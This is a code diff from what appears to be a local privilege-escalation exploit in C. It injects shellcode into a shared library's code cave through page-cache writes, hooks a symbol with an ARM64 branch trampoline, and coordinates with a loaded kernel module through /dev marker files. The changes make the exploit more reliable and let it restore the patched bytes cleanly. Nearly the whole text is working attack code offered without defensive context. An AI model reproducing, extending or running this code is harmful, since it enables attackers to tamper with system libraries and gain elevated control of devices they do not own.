+        printf("restoring %s+0x%zx (%zu bytes)\n", r->path, r->off, r->len);
+        if (patch_file_dw(r->path, (const char *)r->orig, r->len, r->off,
+                          r->use_helper) != 0) {
+            printf("restore write failed for %s+0x%zx\n", r->path, r->off);
+            clean = 0;
+            continue;
+        }
+        cur = malloc(r->len ? r->len : 1);
+        if (!cur) { clean = 0; continue; }
+        if (r->use_helper) {
+            same = read_vendor_content((off_t)r->off, cur, (int)r->len) == 0;
+        } else {
+            int fd = open(r->path, O_RDONLY);
+            same = 0;
+            if (fd >= 0) {
+                same = pread(fd, cur, r->len, (off_t)r->off) == (ssize_t)r->len;
+                close(fd);
+            }
+        }
+        if (!same || memcmp(cur, r->orig, r->len) != 0) {
+            printf("restore verification failed for %s+0x%zx\n", r->path, r->off);
+            clean = 0;
+        } else {
+            r->patched = 0;
+        }
+        free(cur);
+    }
+    return clean ? 0 : -1;
+}
+
+static void dw_regions_free(void) {
+    int i;
+    for (i = 0; i < g_region_count; i++) {
+        free(g_regions[i].orig);
+        g_regions[i].orig = NULL;
+    }
+    g_region_count = 0;
 }
 
 static void cleanup(void) {
-    if (g_libcxx_r.valid) {
-        printf("\n=== cleanup ===\n");
-        printf("restoring trampoline in %s\n", g_libcxx_r.lib);
-        patch_file_dw(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
-                      (size_t)g_libcxx_r.tramp_off, 0);
-        printf("restoring shellcode in %s\n", g_libcxx_r.lib);
-        patch_file_dw(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_len,
-                      (size_t)g_libcxx_r.shell_off, 0);
+    printf("\n=== cleanup ===\n");
+    if (g_region_count > 0 && dw_regions_restore() != 0) {
+        printf("cleanup: page cache may still hold patched bytes "
+               "(reboot is the authoritative reset)\n");
     }
-    /* Best-effort cleanup, same idea as LSPrivilege's fadvise_drop(): page-cache
-     * patches to these two targets have no byte-level restore path. Reboot is
-     * still the authoritative cleanup and drops every page-cache patch. */
-    drop_page_cache(kCrashDump);
-    if (libcxx_ko_target)
-        drop_page_cache(libcxx_ko_target);
+    dw_regions_free();
 }
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
                      size_t shellcode_size);
 
+
 static int patch_hook(const char *lib, const char *sym,
                       char *stage_data, uint32_t stage_len, char *stage_start,
                       char *first_inst_copy, struct PatchRestore *restore) {
-    const uint32_t BRANCH = 0x14000000;
     uint32_t start_delta = (uint32_t)(stage_start - stage_data);
+    uint32_t hook_insn, jmpback;
 
     size_t padded = ((size_t)stage_len + 15u) & ~(size_t)15u;
-    if (padded > sizeof(restore->shell_orig)) {
-        printf("shellcode too large to save (%u)\n", stage_len);
-        return -1;
-    }
 
     uint64_t hook_off, shell_off; uint32_t first_insn;
     printf("Finding symbol offsets for %s:\n", lib);
@@ -481,7 +965,21 @@ static int patch_hook(const char *lib, const char *sym,
     }
     printf("Found: hook=0x%lx shellcode=0x%lx len=%zu\n", hook_off, shell_off, padded);
 
-    uint32_t hook_insn = BRANCH | (((shell_off + start_delta - hook_off) >> 2) & 0x3ffffff);
+    /* Never relocate a PC-relative instruction: the copy in the cave would
+     * reference the cave, not the original address. */
+    if (!dw_insn_relocatable(first_insn)) {
+        printf("%s+0x%lx: first instruction 0x%08x is PC-relative; "
+               "refusing to relocate it\n", lib, hook_off, first_insn);
+        return -1;
+    }
+
+    /* Encoded with a range check rather than masked: a masked immediate
+     * silently jumps somewhere else when the two sites are too far apart. */
+    if (dw_encode_branch(hook_off, shell_off + start_delta, &hook_insn) != 0 ||
+        dw_encode_branch(shell_off + stage_len - 4, hook_off + 4, &jmpback) != 0) {
+        printf("%s: hook/cave branch out of range\n", lib);
+        return -1;
+    }
 
     if (first_insn == hook_insn) {
         /* We cannot prove this is our payload (a stale patch from another
@@ -489,57 +987,64 @@ static int patch_hook(const char *lib, const char *sym,
         printf("%s already has a branch at the hook site; refusing to stack a second hook\n", lib);
         return -1;
     }
-    uint32_t jmpback = BRANCH |
-        (((hook_off + 4) - (shell_off + stage_len - 4)) >> 2 & 0x3ffffff);
     char *buf = calloc(1, padded);
     if (!buf) return -1;
     memcpy(buf, stage_data, stage_len);
     *(uint32_t *)&buf[stage_len - 4] = jmpback;
     *(uint32_t *)&buf[first_inst_copy - stage_data] = first_insn;
 
-    /* Save/restore aligned 16-byte blocks, like LSPrivilege's 43284 backend.
-     * The saved block is what we actually overwrite on this run; if the page
-     * was already modified by an earlier run, restoring it is only a
-     * best-effort cleanup and reboot remains the authoritative reset. */
+    /* Save/restore aligned 16-byte blocks. The snapshots live in the patch
+     * transaction, so cleanup() puts these bytes back like every other
+     * region instead of relying on a reboot. */
     uint64_t tramp_aligned = hook_off & ~(uint64_t)15;
     uint32_t tramp_pos = (uint32_t)(hook_off & 15u);
     uint8_t tramp_blk[16];
-    int ok = 1;
     /* Do not install a hook we cannot uninstall. */
     if (tramp_pos + 4 > 16) { free(buf); return -1; }
-    int fd = open(lib, O_RDONLY);
-    if (fd < 0) { printf("open %s failed: %s\n", lib, strerror(errno)); free(buf); return -1; }
-    /* Restore must be able to put back exactly the bytes it changes. The
-     * first 4-byte branch is patched only after the whole 16-byte block was
-     * saved; shellcode is padded to 16-byte blocks, matching LSPrivilege. */
-    ssize_t sn = pread(fd, restore->shell_orig, padded, (off_t)shell_off);
-    ssize_t tn = pread(fd, tramp_blk, 16, (off_t)tramp_aligned);
-    if (sn != (ssize_t)padded || tn != 16) {
-        printf("pread save failed for %s: shell=%zd/%zu tramp=%zd/16\n", lib, sn, padded, tn);
-        ok = 0;
+    {
+        int fd = open(lib, O_RDONLY);
+        ssize_t tn;
+        if (fd < 0) {
+            printf("open %s failed: %s\n", lib, strerror(errno));
+            free(buf); return -1;
+        }
+        tn = pread(fd, tramp_blk, 16, (off_t)tramp_aligned);
+        close(fd);
+        if (tn != 16) {
+            printf("pread trampoline failed for %s: %zd/16\n", lib, tn);
+            free(buf); return -1;
+        }
     }
-    close(fd);
-    if (!ok) { free(buf); return -1; }
-    memcpy(restore->tramp_orig, tramp_blk, 16);
     memcpy(&tramp_blk[tramp_pos], &hook_insn, 4);
 
-    restore->lib           = lib;
-    restore->shell_off     = shell_off;
-    restore->shell_len     = (uint32_t)padded;
-    restore->tramp_off     = tramp_aligned;
-    restore->tramp_pos     = tramp_pos;
-    restore->valid         = 1;
+    {
+        int shell_region = dw_region_register(lib, (size_t)shell_off, padded, 0);
+        int tramp_region = dw_region_register(lib, (size_t)tramp_aligned, 16, 0);
+        if (shell_region < 0 || tramp_region < 0) {
+            /* The cave is patched first; if its snapshot failed nothing has
+             * been written yet and the caller sees a clean refuse. */
+            printf("cannot snapshot %s hook regions\n", lib);
+            free(buf);
+            return -1;
+        }
+        restore->valid = 1;
 
-    printf("patch: %s <- shellcode (%zu bytes)\n", lib, padded);
-    int ret = patch_file_dw(lib, buf, padded, shell_off, 0);
+        printf("patch: %s <- shellcode (%zu bytes)\n", lib, padded);
+        if (dw_region_patch(shell_region, buf) != 0) {
+            printf("patch: %s shellcode patch failed\n", lib);
+            free(buf);
+            return -1;
+        }
+        printf("patch: %s <- trampoline (16 bytes @ %#llx, word +%u)\n",
+               lib, (unsigned long long)tramp_aligned, tramp_pos);
+        if (dw_region_patch(tramp_region, (const char *)tramp_blk) != 0) {
+            printf("patch: %s trampoline patch failed\n", lib);
+            free(buf);
+            return -1;
+        }
+    }
     free(buf);
-    if (ret) { printf("patch: %s shellcode patch failed: %d\n", lib, ret); return ret; }
-
-    printf("patch: %s <- trampoline (16 bytes @ %#llx, word +%u)\n",
-           lib, (unsigned long long)tramp_aligned, tramp_pos);
-    int ret2 = patch_file_dw(lib, (char *)tramp_blk, 16, (size_t)tramp_aligned, 0);
-    if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
-    return ret2;
+    return 0;
 }
 
 static int createOrphanProcess(void) {
@@ -604,6 +1109,13 @@ static int setup(void) {
     snprintf(mutex_path, 16, "/dev/df%s", g_run_tag);
     if (access(mutex_path, F_OK) == 0)
         unlink(mutex_path); /* stale mutex from an old run/boot blocks O_EXCL */
+
+    /* /dev/dfm0 is the "kernel finished reading the module image" marker and
+     * doubles as the gate on restoring that image. A leftover copy from an
+     * earlier run in the same boot would let cleanup write the image back
+     * while this run's init_module is still reading it, so clear it here: the
+     * marker must come from this run's module. */
+    unlink("/dev/dfm0");
 
     /* tell bootstrap which completion marker to create */
     char conf_path[160];
